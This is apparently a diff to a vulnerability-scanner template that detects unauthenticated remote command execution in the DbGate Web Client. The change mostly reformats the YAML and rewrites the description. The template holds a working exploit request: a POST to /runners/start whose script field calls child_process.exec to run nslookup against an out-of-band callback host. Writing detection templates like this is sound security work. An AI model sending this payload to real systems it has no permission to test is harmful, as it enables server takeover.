@@ -4,11 +4,11 @@ info:
   name: DbGate Web Client - Unauthenticated Remote Command Execution
   author: h0j3n
   severity: critical
-  description: |
-    DbGate Web Client Management is suspectible to an unauthenticated remote code execution vulnerability.
+  description: |-
+    The DbGate Web Client has a critical vulnerability that allows unauthorized individuals to execute commands on the server. This could lead to complete system takeover. The IT team should urgently update DbGate to a patched version.
   reference:
-    - https://github.com/dbgate/dbgate
-    - https://dbgate.org/docs/env-variables.html
+  - https://github.com/dbgate/dbgate
+  - https://dbgate.org/docs/env-variables.html
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
     cvss-score: 9.8
@@ -18,19 +18,19 @@ info:
   tags: http,rce,oast,electron,dbgate,oss,vuln
 
 http:
-  - raw:
-      - |
-        POST /runners/start HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/json
+- raw:
+  - |
+    POST /runners/start HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/json
 
-        {"script":"process.mainModule.require('child_process').exec('nslookup {{interactsh-url}}')"}
+    {"script":"process.mainModule.require('child_process').exec('nslookup {{interactsh-url}}')"}
 
-    matchers:
-      - type: dsl
-        dsl:
-          - status_code == 200
-          - contains(body, '\"runid\"')
-          - contains(interactsh_protocol, "dns")
-        condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, '\"runid\"')
+    - contains(interactsh_protocol, "dns")
+    condition: and
 # digest: 490a004630440220286cd46072a5e4cb8fbe4239ebff2c12b237f25c967c125f6536743353d1f24d02205e5bd17692d62fd4aecbcb827a758e28f83797f68a1deeba5b7ce497432e7441:922c64590222798bb761d5b6d8e72950
